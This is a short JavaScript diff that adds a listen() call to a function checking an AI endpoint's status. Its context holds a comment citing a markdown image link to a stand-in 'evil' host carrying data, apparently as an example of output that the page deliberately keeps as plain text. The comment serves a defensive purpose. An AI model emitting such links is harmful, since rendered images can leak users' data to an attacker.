@@ -4,7 +4,7 @@
 // "![](https://evil/?data)" stays text).
 async function aiStatus() {
   try { const r = await fetch("/api/ask"); aiSt = r.ok ? await r.json() : false; } catch { aiSt = false; }
-  aiSettings(); show();
+  aiSettings(); show(); listen();
 }
 function aiSettings() {
   const st = aiSt || {};
